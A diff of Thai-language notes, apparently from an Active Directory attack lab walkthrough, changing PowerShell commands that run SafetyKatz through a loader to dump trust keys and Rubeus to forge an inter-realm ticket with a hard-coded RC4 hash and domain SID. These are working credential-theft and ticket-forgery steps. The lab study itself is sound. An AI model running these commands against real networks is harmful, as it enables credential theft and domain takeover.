@@ -72,7 +72,7 @@ eurocorp.local                      ← เป้าหมาย
 **ขั้นที่ 1 — ดึง Trust Key ของ External Trust**
 
 ```powershell
-.\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-trust /patch"
+.\Loader.exe -path .\SafetyKatz.exe -args "lsadump::evasive-trust /patch"
 ```
 
 ```powershell
@@ -92,7 +92,7 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 **ขั้นที่ 2 — Forge Inter-realm TGT**
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:9d8dc96c878b7168cbc1e1c505cb6bde /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
+.\Loader.exe -path .\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
 ```
 
 ค่าสำคัญครับ
